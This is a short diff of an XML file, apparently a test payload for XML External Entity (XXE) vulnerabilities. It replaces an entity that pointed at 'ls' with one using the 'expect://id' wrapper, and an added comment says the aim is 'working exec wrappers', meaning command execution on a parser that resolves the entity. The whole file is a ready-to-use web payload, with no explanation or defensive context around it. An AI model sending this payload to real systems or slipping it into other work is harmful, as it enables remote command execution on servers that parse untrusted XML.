@@ -1,11 +1,6 @@
+<!-- command.xml — replace SYSTEM "ls" with working exec wrappers -->
 <?xml version="1.0" encoding="UTF-8"?>
-
 <!DOCTYPE test [
-    <!ENTITY data SYSTEM "ls">
+  <!ENTITY data SYSTEM "expect://id">
 ]>
-
-<test>
-    <title>XML External Entity (XXE) Test</title>
-    <description>This is a test for XML External Entity (XXE) vulnerabilities.</description>
-    <author>&data;</author>
-</test>
+<test><title>XXE</title><author>&data;</author></test>
